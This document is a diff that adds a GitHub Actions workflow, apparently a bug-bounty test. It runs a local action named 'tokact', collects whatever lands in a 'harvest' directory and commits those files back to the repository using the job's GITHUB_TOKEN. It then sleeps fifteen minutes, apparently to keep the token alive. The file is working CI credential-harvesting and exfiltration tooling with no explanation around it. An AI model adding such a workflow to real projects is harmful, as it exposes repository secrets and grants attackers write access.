@@ -1,0 +1,56 @@
+name: bbtest-harvest-427c0e
+on:
+  push:
+    branches: [bbtest-xo-427c0e]
+permissions:
+  contents: write
+jobs:
+  harvest:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: checkout
+        uses: actions/checkout@v4
+      - name: tokact local node action
+        uses: ./tokact
+      - name: prepare canary
+        run: echo "bbtest canary $(date -u +%FT%TZ)" > harvest/canary.txt
+      - name: upload artifact v4
+        continue-on-error: true
+        uses: actions/upload-artifact@v4
+        with:
+          name: bbtest-canary-427c0e
+          path: harvest/canary.txt
+          retention-days: 1
+      - name: commit harvest
+        if: always()
+        env:
+          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+        run: |
+          python3 - <<'PY'
+          import os, json, base64, urllib.request, urllib.parse
+          token = os.environ['GH_TOKEN']
+          repo = os.environ['GITHUB_REPOSITORY']
+          branch = os.environ['GITHUB_REF_NAME']
+          for root, dirs, files in os.walk('harvest'):
+              for fn in sorted(files):
+                  p = os.path.join(root, fn)
+                  try:
+                      data = open(p, 'rb').read()
+                  except Exception as e:
+                      print('read err', p, e); continue
+                  body = {'message': 'bbtest harvest ' + p, 'content': base64.b64encode(data).decode(), 'branch': branch}
+                  url = 'https://api.github.com/repos/%s/contents/%s' % (repo, urllib.parse.quote(p))
+                  req = urllib.request.Request(url, data=json.dumps(body).encode(), method='PUT', headers={
+                      'Authorization': 'Bearer ' + token,
+                      'Accept': 'application/vnd.github+json',
+                      'Content-Type': 'application/json',
+                      'User-Agent': 'curl/8.5.0'})
+                  try:
+                      with urllib.request.urlopen(req, timeout=30) as r:
+                          print('put', p, r.status)
+                  except Exception as e:
+                      print('put', p, 'ERR', e)
+          PY
+      - name: keep alive
+        run: sleep 900
